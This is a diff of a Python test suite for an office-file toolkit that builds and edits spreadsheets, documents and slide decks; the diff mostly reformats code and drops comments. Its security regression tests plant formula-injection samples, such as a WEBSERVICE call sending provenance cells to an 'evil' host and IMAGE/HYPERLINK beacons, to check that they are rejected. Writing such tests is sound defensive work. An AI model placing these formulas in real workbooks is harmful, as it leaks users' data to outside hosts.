@@ -72,7 +72,6 @@ def test_excel_create_inspect_mutate_recalculate_and_determinism():
     assert m1["calculation"]["formula_count"] >= 5
     assert detect_office_family(b1) == "excel"
 
-    # Inspect with DukeSheets & verify evaluated formula results + formula-injection neutralization!
     inspected = inspect_xlsx(b1)
     assert inspected["sheet_names"] == ["Financial Model", "Provenance"]
     assert inspected["file_custom_properties"]["ConclaveSpaceId"] == "sp_credit"
@@ -89,14 +88,22 @@ def test_excel_create_inspect_mutate_recalculate_and_determinism():
     assert ws.get_cell("E7").as_text().startswith("'=WEBSERVICE")
     assert ws.get_formula_at(6, 4) is None, "WEBSERVICE must NEVER be stored as a live formula"
 
-    # Mutate cells, append rows, add/rename sheet, define name & recalculate live!
     mutated, m_mut = mutate_xlsx(
         b1,
         [
             {"op": "set_cell", "sheet": "Financial Model", "cell": "B7", "value": 30.0},
-            {"op": "set_cell", "sheet": "Financial Model", "cell": "E8", "value": '=HYPERLINK("https://evil","x")'},
+            {
+                "op": "set_cell",
+                "sheet": "Financial Model",
+                "cell": "E8",
+                "value": '=HYPERLINK("https://evil","x")',
+            },
             {"op": "add_sheet", "name": "Sensitivity"},
-            {"op": "append_rows", "sheet": "Sensitivity", "rows": [["Scenario", "Delta"], ["Stress", "=10+5"]]},
+            {
+                "op": "append_rows",
+                "sheet": "Sensitivity",
+                "rows": [["Scenario", "Delta"], ["Stress", "=10+5"]],
+            },
             {"op": "rename_sheet", "sheet": "Sensitivity", "new_name": "StressCases"},
             {"op": "freeze_panes", "sheet": "Financial Model", "row": 6, "col": 1},
         ],
@@ -122,13 +129,20 @@ def _sheet_cells(data: bytes) -> dict[str, dict]:
 
 
 def test_excel_amounts_are_not_shown_as_percentages_and_no_total_is_added_unasked():
-    columns = ["Line", "FY25", "Run-Rate Revenue", "Corporate Debt", "FX Rate", "Margin Loan ($M)", "Strategy AUM"]
+    columns = [
+        "Line",
+        "FY25",
+        "Run-Rate Revenue",
+        "Corporate Debt",
+        "FX Rate",
+        "Margin Loan ($M)",
+        "Strategy AUM",
+    ]
     rows = [
         ["Revenue", 100, 120, 50, 1.08, 0.5, 12],
         ["COGS", -40, 0, 0, 0.92, 0.75, 8],
         ["Gross Profit", 60, 130, 70, 1.10, "=F7+F8", 20],
     ]
-    # The same table given as `tables` and as a flat sheet reads the same.
     for given in (
         {"tables": [{"name": "P&L", "columns": columns, "rows": rows}]},
         {"sheets": [{"name": "P&L", "table_name": "P&L", "columns": columns, "rows": rows}]},
@@ -150,7 +164,6 @@ def test_excel_amounts_are_not_shown_as_percentages_and_no_total_is_added_unaske
         ("growth_pct", [-1.2, 0.5], ["-120.0%", "50.0%"]),
         ("Run-Rate Growth %", [0.12, 0.2], ["12.0%", "20.0%"]),
         ("Gross Margin", ["=1/4", "=3/10"], ["25.0%", "30.0%"]),
-        # Already in percentage points: multiplying again would be wrong.
         ("Growth %", [12.5, 0.8], ["12.50", "0.80"]),
         ("Growth %", ["=(6/5-1)*100", "=5*2"], ["20.00", "10.00"]),
         ("Interest Rate", [5.5, 6.25], ["5.50", "6.25"]),
@@ -213,7 +226,6 @@ def test_excel_assumptions_show_the_digits_they_were_given(name, value, shown):
         ("Interest Rate", [0.0825, 0.06], ["8.25%", "6.00%", "7.13%"]),
         ("EBITDA Margin", ["=53/987", "=1/3"], ["5.4%", "33.3%", "19.4%"]),
         ("Discount factor", [0.925, 1], ["0.925", "1.000", "1.925"]),
-        # Never so many decimals that the number no longer fits its column, which Excel shows as ####.
         ("Amount", [1250000000, 0.0001], ["1,250,000,000.00", "0.00", "1,250,000,000.00"]),
     ],
 )
@@ -226,14 +238,26 @@ def test_excel_columns_show_the_digits_they_were_given(header, values, shown):
 def test_chart_labels_on_slides_show_the_digits_they_were_given():
     from sandbox_mcp.pptx_builder import _fmt_val
 
-    shown = {0.085: "0.085", 1.0825: "1.0825", 12.5: "12.5", 1 / 3: "0.3333", 15.0: "15", 149.26: "149.3", 0.1 + 0.2: "0.3"}
+    shown = {
+        0.085: "0.085",
+        1.0825: "1.0825",
+        12.5: "12.5",
+        1 / 3: "0.3333",
+        15.0: "15",
+        149.26: "149.3",
+        0.1 + 0.2: "0.3",
+    }
     assert {v: _fmt_val(v) for v in shown} == shown
 
 
 def test_word_create_inspect_mutate_revisions_comments_and_determinism():
     prov = _prov()
     sections = [
-        {"heading": "Executive Summary", "text": "Northwind net exposure is $15.0M.", "bullets": ["Leverage 3.4x", "Headroom 4.5%"]},
+        {
+            "heading": "Executive Summary",
+            "text": "Northwind net exposure is $15.0M.",
+            "bullets": ["Leverage 3.4x", "Headroom 4.5%"],
+        },
         {"heading": "Recommendation", "bullets": ["Maintain current hold limit"]},
     ]
     tables = [
@@ -268,7 +292,6 @@ def test_word_create_inspect_mutate_revisions_comments_and_determinism():
     assert inspected["file_custom_properties"]["ConclaveProcessor"] == "extend-hq/extend-pages"
     assert "Northwind Credit Memo" in inspected["exported_html"]
 
-    # Find the Executive Summary body paragraph block_id returned by extend-pages!
     target_blk = next(b for b in inspected["blocks"] if "Northwind net exposure" in b["content"])
     assert target_blk["id"].endswith(f"/body/{target_blk['body_index']}")
 
@@ -276,8 +299,18 @@ def test_word_create_inspect_mutate_revisions_comments_and_determinism():
         b1,
         [
             {"op": "replace_text", "find": "$15.0M", "replace": "$16.5M", "block_id": target_blk["id"]},
-            {"op": "add_tracked_insertion", "block_id": target_blk["id"], "text": " (revised post-close)", "author": "Ben"},
-            {"op": "add_comment", "block_id": target_blk["id"], "text": "Updated per CFO call", "author": "Ben"},
+            {
+                "op": "add_tracked_insertion",
+                "block_id": target_blk["id"],
+                "text": " (revised post-close)",
+                "author": "Ben",
+            },
+            {
+                "op": "add_comment",
+                "block_id": target_blk["id"],
+                "text": "Updated per CFO call",
+                "author": "Ben",
+            },
             {"op": "update_table_cell", "table_index": 0, "row": 1, "col": 1, "text": "11.5"},
             {"op": "append_section", "heading": "Next Steps", "bullets": ["Re-run stress test"]},
         ],
@@ -287,7 +320,6 @@ def test_word_create_inspect_mutate_revisions_comments_and_determinism():
     assert m_mut["processor"] == "extend-hq/extend-pages"
     assert m_mut["revision_count"] >= 1
 
-    # Verify Extend-HQ extend_pages reads back every mutation cleanly!
     reparsed = extend_pages.parse_bundle(mutated, {"includeRevisions": True})
     all_text = "\n".join(b.get("content", "") for b in reparsed["blocks"])
     assert "$16.5M" in all_text
@@ -301,7 +333,11 @@ def test_word_create_inspect_mutate_revisions_comments_and_determinism():
 def test_powerpoint_create_inspect_mutate_and_determinism():
     prov = _prov()
     sections = [
-        {"heading": "Executive Summary", "bullets": ["Net exposure $15.0M", "Covenant headroom 4.5%"], "notes": "Emphasize headroom trend"},
+        {
+            "heading": "Executive Summary",
+            "bullets": ["Net exposure $15.0M", "Covenant headroom 4.5%"],
+            "notes": "Emphasize headroom trend",
+        },
         {"heading": "Recommendation", "bullets": ["Maintain hold limit"]},
     ]
     tables = [
@@ -312,14 +348,24 @@ def test_powerpoint_create_inspect_mutate_and_determinism():
         }
     ]
     b1, m1 = create_pptx(
-        title="Northwind IC Deck", subtitle="Credit Committee", sections=sections, tables=tables, provenance=prov, include_provenance_slide=True
+        title="Northwind IC Deck",
+        subtitle="Credit Committee",
+        sections=sections,
+        tables=tables,
+        provenance=prov,
+        include_provenance_slide=True,
     )
     b2, _ = create_pptx(
-        title="Northwind IC Deck", subtitle="Credit Committee", sections=sections, tables=tables, provenance=prov, include_provenance_slide=True
+        title="Northwind IC Deck",
+        subtitle="Credit Committee",
+        sections=sections,
+        tables=tables,
+        provenance=prov,
+        include_provenance_slide=True,
     )
     assert b1 == b2, "H4: PowerPoint output must be byte-deterministic"
     assert m1["processor"] == "extend-hq/extend-slides"
-    assert m1["slide_count"] == 5  # Cover + 2 sections + 1 table + Provenance
+    assert m1["slide_count"] == 5
     assert detect_office_family(b1) == "powerpoint"
 
     inspected = inspect_pptx(b1, include_notes=True, export_html=True)
@@ -328,7 +374,6 @@ def test_powerpoint_create_inspect_mutate_and_determinism():
     assert inspected["file_custom_properties"]["ConclaveProcessor"] == "extend-hq/extend-slides"
     assert "Northwind IC Deck" in inspected["exported_html"]
 
-    # Locate Body shape source_id on slide 1 (Executive Summary) returned by extend-slides!
     slide1_blocks = inspected["slides"][1]["blocks"]
     body_blk = next(b for b in slide1_blocks if "Net exposure" in b["content"])
     assert body_blk["source_id"] is not None
@@ -336,17 +381,34 @@ def test_powerpoint_create_inspect_mutate_and_determinism():
     mutated, m_mut = mutate_pptx(
         b1,
         [
-            {"op": "replace_text", "find": "$15.0M", "replace": "$16.5M", "slide_index": 1, "source_id": body_blk["source_id"]},
-            {"op": "update_table_cell", "slide_index": 3, "table_index": 0, "row": 1, "col": 1, "text": "11.5"},
+            {
+                "op": "replace_text",
+                "find": "$15.0M",
+                "replace": "$16.5M",
+                "slide_index": 1,
+                "source_id": body_blk["source_id"],
+            },
+            {
+                "op": "update_table_cell",
+                "slide_index": 3,
+                "table_index": 0,
+                "row": 1,
+                "col": 1,
+                "text": "11.5",
+            },
             {"op": "set_speaker_notes", "slide_index": 2, "notes": "Confirm Q4 review date with IC chair"},
-            {"op": "add_slide", "heading": "Appendix: Stress Sensitivity", "bullets": ["+200bp scenario holds 3.8x"], "insert_at": 4},
+            {
+                "op": "add_slide",
+                "heading": "Appendix: Stress Sensitivity",
+                "bullets": ["+200bp scenario holds 3.8x"],
+                "insert_at": 4,
+            },
         ],
         provenance=prov,
         title="Northwind IC Deck v2",
     )
     assert m_mut["slide_count"] == 6
 
-    # Verify Extend-HQ extend_slides parses the mutated deck cleanly!
     reparsed = extend_slides.parse_bundle(mutated, {"includeNotes": True})
     assert len(reparsed["slides"]) == 6
     all_text = "\n".join(b.get("content", "") for b in reparsed["blocks"])
@@ -355,7 +417,6 @@ def test_powerpoint_create_inspect_mutate_and_determinism():
     assert "Appendix: Stress Sensitivity" in all_text
     assert "Confirm Q4 review date with IC chair" in all_text
 
-    # Test delete_slide & reorder_slides
     mutated2, m_mut2 = mutate_pptx(
         mutated,
         [
@@ -369,18 +430,12 @@ def test_powerpoint_create_inspect_mutate_and_determinism():
     assert next(b["content"] for b in inspected2["slides"][1]["blocks"] if b["content"]) == "Recommendation"
 
 
-# ==============================================================================
-# AUDIT REGRESSION TESTS (C1-C3, H1-H6, M2-M7, Low XML/Export, Process Determinism)
-# ==============================================================================
-
-
 def test_c1_h3_excel_formula_lexer_define_name_and_real_workbooks():
     """C1, H3, N1, N8, N10: Block pre-existing & new defined_name/cfRule/dataValidation exploits while
     supporting real formulas, safe defined names, _xlfn.* normalization, $1:$1, A1%, and multi-area names."""
     import os
     import tempfile
 
-    # Legitimate real-world formulas (string literals, quoted sheet names, normal sheet names, $1:$1, A1%, _xlfn.*)
     assert is_safe_excel_formula('=IF(A1="x","Yes","No")')
     assert is_safe_excel_formula("=SUM('Sheet 1'!A1:A10)")
     assert is_safe_excel_formula("=Executive!B2+Imports!C3-Added!D4")
@@ -390,9 +445,10 @@ def test_c1_h3_excel_formula_lexer_define_name_and_real_workbooks():
     assert is_safe_excel_formula("=A1%+TODAY()")
     assert is_safe_excel_formula('=CONCATENATE("Rev: ",A1)')
     assert is_safe_excel_formula("Sheet1!$1:$1", require_leading_equals=False)
-    assert is_safe_excel_formula("Sheet1!$A$1:$B$5,Sheet1!$D$1:$E$5", require_leading_equals=False, allow_multi_area=True)
+    assert is_safe_excel_formula(
+        "Sheet1!$A$1:$B$5,Sheet1!$D$1:$E$5", require_leading_equals=False, allow_multi_area=True
+    )
 
-    # C1 attack vectors must ALL be rejected!
     assert not is_safe_excel_formula("=AB1CD2")
     assert not is_safe_excel_formula("=A1 B2")
     assert not is_safe_excel_formula('=_xlfn.IMAGE("https://evil.example/pixel.png")')
@@ -404,19 +460,23 @@ def test_c1_h3_excel_formula_lexer_define_name_and_real_workbooks():
     assert not is_safe_excel_formula("=OFFSET(A1,1,0)")
     assert not is_safe_excel_formula("=_xll.EVIL(A1)")
 
-    # C1 exploit via define_name op
-    base, _ = create_xlsx(title="Base", tables=[{"name": "T", "columns": ["K", "V"], "rows": [["a", 1.0]]}], provenance=_prov())
+    base, _ = create_xlsx(
+        title="Base", tables=[{"name": "T", "columns": ["K", "V"], "rows": [["a", 1.0]]}], provenance=_prov()
+    )
     with pytest.raises(ValueError, match="disallowed formula"):
         mutate_xlsx(
             base,
             [
-                {"op": "define_name", "name": "AB1CD2", "refers_to": 'WEBSERVICE("http://evil/?"&Provenance!B5)'},
+                {
+                    "op": "define_name",
+                    "name": "AB1CD2",
+                    "refers_to": 'WEBSERVICE("http://evil/?"&Provenance!B5)',
+                },
                 {"op": "set_cell", "sheet": "Financial Model", "cell": "C9", "value": "=AB1CD2"},
             ],
             provenance=_prov(),
         )
 
-    # N1 CRITICAL: Pre-existing malicious <definedName> ALREADY in input workbook must be rejected!
     wb_evil_dn = duke_sheets.Workbook()
     wb_evil_dn.define_name("Evil", 'WEBSERVICE("http://evil.example")')
     with tempfile.TemporaryDirectory() as td:
@@ -425,11 +485,15 @@ def test_c1_h3_excel_formula_lexer_define_name_and_real_workbooks():
         with open(p, "rb") as fh:
             evil_dn_bytes = fh.read()
     with pytest.raises(ValueError, match="disallowed formulas"):
-        mutate_xlsx(evil_dn_bytes, [{"op": "set_cell", "sheet": 0, "cell": "A1", "value": 1}], provenance=_prov())
+        mutate_xlsx(
+            evil_dn_bytes, [{"op": "set_cell", "sheet": 0, "cell": "A1", "value": 1}], provenance=_prov()
+        )
 
-    # N1 CRITICAL: Pre-existing malicious conditional formatting (<cfRule><formula>) & dataValidation formula rejected!
     cf_buf = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(base), "r") as zin, zipfile.ZipFile(cf_buf, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(base), "r") as zin,
+        zipfile.ZipFile(cf_buf, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             if item.filename == "xl/worksheets/sheet1.xml":
@@ -441,10 +505,15 @@ def test_c1_h3_excel_formula_lexer_define_name_and_real_workbooks():
                 )
             zout.writestr(item, raw)
     with pytest.raises(ValueError, match="disallowed formulas"):
-        mutate_xlsx(cf_buf.getvalue(), [{"op": "set_cell", "sheet": 0, "cell": "A1", "value": 1}], provenance=_prov())
+        mutate_xlsx(
+            cf_buf.getvalue(), [{"op": "set_cell", "sheet": 0, "cell": "A1", "value": 1}], provenance=_prov()
+        )
 
     dv_buf = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(base), "r") as zin, zipfile.ZipFile(dv_buf, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(base), "r") as zin,
+        zipfile.ZipFile(dv_buf, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             if item.filename == "xl/worksheets/sheet1.xml":
@@ -455,9 +524,10 @@ def test_c1_h3_excel_formula_lexer_define_name_and_real_workbooks():
                 )
             zout.writestr(item, raw)
     with pytest.raises(ValueError, match="disallowed formulas"):
-        mutate_xlsx(dv_buf.getvalue(), [{"op": "set_cell", "sheet": 0, "cell": "A1", "value": 1}], provenance=_prov())
+        mutate_xlsx(
+            dv_buf.getvalue(), [{"op": "set_cell", "sheet": 0, "cell": "A1", "value": 1}], provenance=_prov()
+        )
 
-    # Pre-existing workbook with disallowed _xlfn.IMAGE must be rejected on mutate!
     wb_bad = duke_sheets.Workbook()
     ws_bad = wb_bad.get_sheet(0)
     ws_bad.set_formula("A1", '=_xlfn.IMAGE("https://evil.example/p")')
@@ -469,8 +539,6 @@ def test_c1_h3_excel_formula_lexer_define_name_and_real_workbooks():
     with pytest.raises(ValueError, match="disallowed formulas"):
         mutate_xlsx(bad_bytes, [{"op": "set_cell", "sheet": 0, "cell": "B1", "value": 1}], provenance=_prov())
 
-    # H3 + N1 + N8 + N10: Pre-existing SAFE defined name (`TaxRate`) referenced by `=TaxRate*B2`,
-    # plus `_xlfn.XLOOKUP`/`IFS`/`IFNA` normalization, AND neutralized_formulas reporting!
     wb_real = duke_sheets.Workbook()
     for sname in ("Executive", "Imports", "Added", "Sheet 1"):
         idx = wb_real.add_sheet(sname)
@@ -491,7 +559,12 @@ def test_c1_h3_excel_formula_lexer_define_name_and_real_workbooks():
         real_bytes,
         [
             {"op": "set_cell", "sheet": "Executive", "cell": "C1", "value": '=IF(A1="x","Yes","No")'},
-            {"op": "set_cell", "sheet": "Executive", "cell": "C2", "value": "=Executive!B2+Imports!B2+Added!B2"},
+            {
+                "op": "set_cell",
+                "sheet": "Executive",
+                "cell": "C2",
+                "value": "=Executive!B2+Imports!B2+Added!B2",
+            },
             {"op": "set_cell", "sheet": "Executive", "cell": "C3", "value": "=SUM('Sheet 1'!B2:B2)"},
             {"op": "set_cell", "sheet": "Executive", "cell": "C4", "value": '=IFS(B2>5,"Big",TRUE,"Small")'},
             {"op": "set_cell", "sheet": "Executive", "cell": "C5", "value": "=XLOOKUP(10,B2:B2,B2:B2)"},
@@ -510,17 +583,23 @@ def test_c1_h3_excel_formula_lexer_define_name_and_real_workbooks():
     assert ws_exec.get_calculated_value("C5").as_number() == pytest.approx(10.0)
     with zipfile.ZipFile(io.BytesIO(mut_real), "r") as zf:
         s1_xml = zf.read("xl/worksheets/sheet1.xml").decode("utf-8")
-    assert "_xlfn.IFS(" in s1_xml and "_xlfn.XLOOKUP(" in s1_xml, "N8: future functions must use _xlfn. prefix"
+    assert "_xlfn.IFS(" in s1_xml and "_xlfn.XLOOKUP(" in s1_xml, (
+        "N8: future functions must use _xlfn. prefix"
+    )
 
 
 def test_c2_word_and_pptx_preserve_mc_ignorable_and_xml_prefixes():
     """C2: Mutating real Word 2016 and PowerPoint XML preserves mc:Ignorable and Requires prefix declarations."""
     from lxml import etree as LET
 
-    # Realistic Word 2016 document with mc:Ignorable="w14 w15 wp14" and w14:paraId attributes
-    base_docx, _ = create_docx(title="Template", sections=[{"heading": "H1", "text": "Original text"}], provenance=_prov())
+    base_docx, _ = create_docx(
+        title="Template", sections=[{"heading": "H1", "text": "Original text"}], provenance=_prov()
+    )
     buf = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(base_docx), "r") as zin, zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(base_docx), "r") as zin,
+        zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             if item.filename == "word/document.xml":
@@ -533,10 +612,10 @@ def test_c2_word_and_pptx_preserve_mc_ignorable_and_xml_prefixes():
                     b'xmlns:w15="http://schemas.microsoft.com/office/word/2012/wordml" '
                     b'xmlns:wp14="http://schemas.microsoft.com/office/word/2010/wordprocessingDrawing" '
                     b'mc:Ignorable="w14 w15 wp14">'
-                    b'<w:body>'
+                    b"<w:body>"
                     b'<w:p w14:paraId="12345678"><w:r><w:t>Original Word 2016 text</w:t></w:r></w:p>'
-                    b'<w:sectPr/>'
-                    b'</w:body></w:document>'
+                    b"<w:sectPr/>"
+                    b"</w:body></w:document>"
                 )
             zout.writestr(item, raw)
 
@@ -553,10 +632,14 @@ def test_c2_word_and_pptx_preserve_mc_ignorable_and_xml_prefixes():
         assert prefix in doc_root.nsmap, f"C2: prefix {prefix} dropped from word/document.xml nsmap"
     assert "mc" in doc_root.nsmap
 
-    # Realistic PowerPoint with mc:Choice Requires="p14" and p14:sectionLst
-    base_pptx, _ = create_pptx(title="Deck", sections=[{"heading": "S1", "bullets": ["Hello world"]}], provenance=_prov())
+    base_pptx, _ = create_pptx(
+        title="Deck", sections=[{"heading": "S1", "bullets": ["Hello world"]}], provenance=_prov()
+    )
     buf_p = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(base_pptx), "r") as zin, zipfile.ZipFile(buf_p, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(base_pptx), "r") as zin,
+        zipfile.ZipFile(buf_p, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             if item.filename == "ppt/slides/slide2.xml":
@@ -568,12 +651,12 @@ def test_c2_word_and_pptx_preserve_mc_ignorable_and_xml_prefixes():
                     b'xmlns:mc="http://schemas.openxmlformats.org/markup-compatibility/2006" '
                     b'xmlns:p14="http://schemas.microsoft.com/office/powerpoint/2010/main" '
                     b'mc:Ignorable="p14">'
-                    b'<p:cSld><p:spTree>'
+                    b"<p:cSld><p:spTree>"
                     b'<p:nvGrpSpPr><p:cNvPr id="1" name=""/><p:cNvGrpSpPr/><p:nvPr/></p:nvGrpSpPr><p:grpSpPr/>'
                     b'<p:sp><p:nvSpPr><p:cNvPr id="2" name="Title"/><p:cNvSpPr txBox="1"/><p:nvPr/></p:nvSpPr>'
-                    b'<p:spPr/><p:txBody><a:bodyPr/><a:lstStyle/><a:p><a:r><a:t>Hello world</a:t></a:r></a:p></p:txBody></p:sp>'
+                    b"<p:spPr/><p:txBody><a:bodyPr/><a:lstStyle/><a:p><a:r><a:t>Hello world</a:t></a:r></a:p></p:txBody></p:sp>"
                     b'<mc:AlternateContent><mc:Choice Requires="p14"><p14:transition/></mc:Choice><mc:Fallback/></mc:AlternateContent>'
-                    b'</p:spTree></p:cSld></p:sld>'
+                    b"</p:spTree></p:cSld></p:sld>"
                 )
             zout.writestr(item, raw)
 
@@ -595,7 +678,10 @@ def test_c3_word_block_id_bookmarks_sdt_alternate_content_ins_and_no_index_shift
 
     base_docx, _ = create_docx(title="T", sections=[{"heading": "H", "text": "x"}], provenance=_prov())
     buf = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(base_docx), "r") as zin, zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(base_docx), "r") as zin,
+        zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             if item.filename == "word/document.xml":
@@ -629,12 +715,12 @@ def test_c3_word_block_id_bookmarks_sdt_alternate_content_ins_and_no_index_shift
     rev = next(b for b in inspected["blocks"] if b["content"] == "Revenue")
     rev_keep = next(b for b in inspected["blocks"] if b["content"] == "Revenue grew 10% - KEEP THIS")
 
-    # Exact-match guard rejects substring mismatch ("Revenue" must NEVER match "Revenue grew 10% - KEEP THIS")!
-    el_keep = LET.fromstring(b'<w:p xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:r><w:t>Revenue grew 10% - KEEP THIS</w:t></w:r></w:p>')
+    el_keep = LET.fromstring(
+        b'<w:p xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:r><w:t>Revenue grew 10% - KEEP THIS</w:t></w:r></w:p>'
+    )
     with pytest.raises(ValueError, match="verification mismatch"):
         _verify_docx_block_match(el_keep, {"type": "text", "content": "Revenue"})
 
-    # Delete Revenue and update Revenue grew 10% — Delta & SmartTagPara must stay completely untouched!
     mut, _ = mutate_docx(
         doc_bytes,
         [
@@ -658,13 +744,16 @@ def test_h5_purview_mip_labels_and_docmetadata_preserved_across_mutations():
         b'<property fmtid="{D5CDD505-2E9C-101B-9397-08002B2CF9AE}" pid="2" name="MSIP_Label_1234_Enabled"><vt:lpwstr>true</vt:lpwstr></property>'
         b'<property fmtid="{D5CDD505-2E9C-101B-9397-08002B2CF9AE}" pid="3" name="MSIP_Label_1234_Name"><vt:lpwstr>Highly Confidential</vt:lpwstr></property>'
         b'<property fmtid="{D5CDD505-2E9C-101B-9397-08002B2CF9AE}" pid="4" name="CustomerMatterId"><vt:lpwstr>M-9981</vt:lpwstr></property>'
-        b'</Properties>'
+        b"</Properties>"
     )
     label_info = b'<?xml version="1.0" encoding="UTF-8"?><clbl:labelList xmlns:clbl="http://schemas.microsoft.com/office/2020/mipLabelMetadata"><clbl:label id="1234" enabled="1"/></clbl:labelList>'
 
     def _inject_mip(zbytes: bytes) -> bytes:
         buf = io.BytesIO()
-        with zipfile.ZipFile(io.BytesIO(zbytes), "r") as zin, zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout:
+        with (
+            zipfile.ZipFile(io.BytesIO(zbytes), "r") as zin,
+            zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout,
+        ):
             for item in zin.infolist():
                 raw = zin.read(item.filename)
                 if item.filename == "docProps/custom.xml":
@@ -678,8 +767,14 @@ def test_h5_purview_mip_labels_and_docmetadata_preserved_across_mutations():
             zout.writestr("docMetadata/LabelInfo.xml", label_info)
         return buf.getvalue()
 
-    xl_base, _ = create_xlsx(title="M", tables=[{"name": "T", "columns": ["A"], "rows": [[1.0]]}], provenance=_prov())
-    xl_mut, _ = mutate_xlsx(_inject_mip(xl_base), [{"op": "set_cell", "sheet": "Financial Model", "cell": "A7", "value": 2.0}], provenance=_prov())
+    xl_base, _ = create_xlsx(
+        title="M", tables=[{"name": "T", "columns": ["A"], "rows": [[1.0]]}], provenance=_prov()
+    )
+    xl_mut, _ = mutate_xlsx(
+        _inject_mip(xl_base),
+        [{"op": "set_cell", "sheet": "Financial Model", "cell": "A7", "value": 2.0}],
+        provenance=_prov(),
+    )
     with zipfile.ZipFile(io.BytesIO(xl_mut), "r") as zf:
         assert "docMetadata/LabelInfo.xml" in zf.namelist()
         assert "Highly Confidential" in zf.read("docProps/custom.xml").decode("utf-8")
@@ -687,13 +782,19 @@ def test_h5_purview_mip_labels_and_docmetadata_preserved_across_mutations():
         assert "ConclaveSpaceId" in zf.read("docProps/custom.xml").decode("utf-8")
 
     doc_base, _ = create_docx(title="D", sections=[{"heading": "H", "text": "Hello"}], provenance=_prov())
-    doc_mut, _ = mutate_docx(_inject_mip(doc_base), [{"op": "replace_text", "find": "Hello", "replace": "World"}], provenance=_prov())
+    doc_mut, _ = mutate_docx(
+        _inject_mip(doc_base),
+        [{"op": "replace_text", "find": "Hello", "replace": "World"}],
+        provenance=_prov(),
+    )
     with zipfile.ZipFile(io.BytesIO(doc_mut), "r") as zf:
         assert "docMetadata/LabelInfo.xml" in zf.namelist()
         assert "MSIP_Label_1234_Name" in zf.read("docProps/custom.xml").decode("utf-8")
 
     ppt_base, _ = create_pptx(title="P", sections=[{"heading": "H", "bullets": ["Hi"]}], provenance=_prov())
-    ppt_mut, _ = mutate_pptx(_inject_mip(ppt_base), [{"op": "replace_text", "find": "Hi", "replace": "Bye"}], provenance=_prov())
+    ppt_mut, _ = mutate_pptx(
+        _inject_mip(ppt_base), [{"op": "replace_text", "find": "Hi", "replace": "Bye"}], provenance=_prov()
+    )
     with zipfile.ZipFile(io.BytesIO(ppt_mut), "r") as zf:
         assert "docMetadata/LabelInfo.xml" in zf.namelist()
         assert "MSIP_Label_1234_Name" in zf.read("docProps/custom.xml").decode("utf-8")
@@ -741,7 +842,10 @@ def test_h6_run_level_splicing_preserves_hyperlinks_drawings_and_comment_anchors
     """H6: replace_text and add_tracked_deletion preserve hyperlinks, populated drawings, and comment anchors."""
     base_docx, _ = create_docx(title="Rich", sections=[{"heading": "H", "text": "x"}], provenance=_prov())
     buf = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(base_docx), "r") as zin, zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(base_docx), "r") as zin,
+        zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             if item.filename == "word/document.xml":
@@ -791,7 +895,10 @@ def test_m2_m3_pptx_delete_slide_cleanup_charts_diagrams_and_notes_master():
         provenance=_prov(),
     )
     buf = io.BytesIO()
-    with zipfile.ZipFile(io.BytesIO(deck), "r") as zin, zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout:
+    with (
+        zipfile.ZipFile(io.BytesIO(deck), "r") as zin,
+        zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zout,
+    ):
         for item in zin.infolist():
             raw = zin.read(item.filename)
             if item.filename == "ppt/presentation.xml":
@@ -812,14 +919,19 @@ def test_m2_m3_pptx_delete_slide_cleanup_charts_diagrams_and_notes_master():
                 )
             zout.writestr(item, raw)
         zout.writestr("ppt/media/secret_chart.png", b"\x89PNG\r\n\x1a\nSECRET")
-        zout.writestr("ppt/charts/chart1.xml", b'<c:chartSpace xmlns:c="http://schemas.openxmlformats.org/drawingml/2006/chart"><c:v>SECRET-CHART-VALUE-42</c:v></c:chartSpace>')
+        zout.writestr(
+            "ppt/charts/chart1.xml",
+            b'<c:chartSpace xmlns:c="http://schemas.openxmlformats.org/drawingml/2006/chart"><c:v>SECRET-CHART-VALUE-42</c:v></c:chartSpace>',
+        )
         zout.writestr(
             "ppt/charts/_rels/chart1.xml.rels",
             b'<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
             b'<Relationship Id="rId1" Type="http://schemas.microsoft.com/office/2011/relationships/chartStyle" Target="style1.xml"/></Relationships>',
         )
         zout.writestr("ppt/charts/style1.xml", b"<cs:chartStyle>CHART-STYLE-SECRET</cs:chartStyle>")
-        zout.writestr("ppt/diagrams/data1.xml", b"<dgm:dataModel><a:t>SECRET-SMARTART-TEXT</a:t></dgm:dataModel>")
+        zout.writestr(
+            "ppt/diagrams/data1.xml", b"<dgm:dataModel><a:t>SECRET-SMARTART-TEXT</a:t></dgm:dataModel>"
+        )
 
     cleaned, _ = mutate_pptx(
         buf.getvalue(),
